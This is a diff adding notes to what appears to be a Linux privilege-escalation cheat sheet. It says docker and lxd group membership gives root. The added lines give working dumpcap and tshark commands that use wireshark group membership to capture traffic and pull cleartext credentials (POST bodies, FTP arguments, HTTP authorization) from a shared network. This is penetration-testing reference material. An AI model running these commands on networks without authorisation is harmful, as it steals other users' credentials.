@@ -3013,6 +3013,10 @@ groups
 
 # docker group → instant root (see 4.11)
 # lxd/lxc group → instant root (see 4.11)
+# wireshark group → packet capture via dumpcap's file caps (tcpdump itself is NOT granted):
+#   getcap /usr/bin/dumpcap ; dumpcap -i <IFACE> -a duration:120 -w /tmp/c.pcap
+#   tshark -r /tmp/c.pcap -Y 'http.request.method==POST || ftp || http.authorization' -T fields -e http.file_data -e ftp.request.arg
+#   on a Wi-Fi-joined host this is cleartext creds from the shared segment; stop your own scans first or you capture yourself
 # NOTE: if group is in /etc/group for your user but not in current `id` output,
 # activate it with: newgrp docker  (or newgrp lxd)
 
